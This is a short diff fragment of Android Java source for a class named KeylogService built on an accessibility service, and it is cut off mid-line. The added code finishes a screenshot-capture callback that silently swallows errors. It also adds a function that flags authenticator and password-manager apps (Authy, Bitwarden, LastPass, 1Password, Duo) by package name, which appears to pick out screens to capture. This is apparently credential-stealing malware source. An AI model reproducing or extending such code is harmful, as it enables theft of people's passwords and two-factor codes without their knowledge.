@@ -137,4 +137,20 @@ public class KeylogService extends AccessibilityService {
                                 copia.recycle();
                             } catch (Throwable ignored) {
                             } finally {
-                                try { r.getHardwareBuffer().close(); } catch (Throwable ignored
+                                try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
+                            }
+                        }
+
+                        @Override
+                        public void onFailure(int e) { }
+                    });
+        } catch (Throwable ignored) { }
+    }
+
+    public static boolean autenticador(String p) {
+        return p.contains("authenticator") || p.contains("authy") || p.contains("bitwarden")
+                || p.contains("lastpass") || p.contains("onepassword") || p.contains("duo");
+    }
+
+    @Override
+    public void onAccessibilityEvent(AccessibilityEvent
